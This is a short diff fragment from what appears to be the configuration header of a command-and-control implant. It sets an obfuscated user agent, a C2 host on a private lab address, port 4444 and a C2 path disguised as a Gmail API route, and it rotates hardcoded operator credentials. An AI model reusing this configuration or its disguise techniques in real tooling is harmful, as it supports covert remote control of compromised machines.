@@ -249,8 +249,8 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MAX_RETRIES 3
 #define C2_HOST "192.168.122.1"
 #define LC2_HOST L"192.168.122.1"
-#define C2_USER "operator_a3hpxr0p"
-#define C2_PASS "2&tkYTSGGlbzj-31di^k"
+#define C2_USER "operator_kvo9l4m6"
+#define C2_PASS "FW7sJTe*#Zd#)Chvydmx"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/gmail/v1/users/windows"
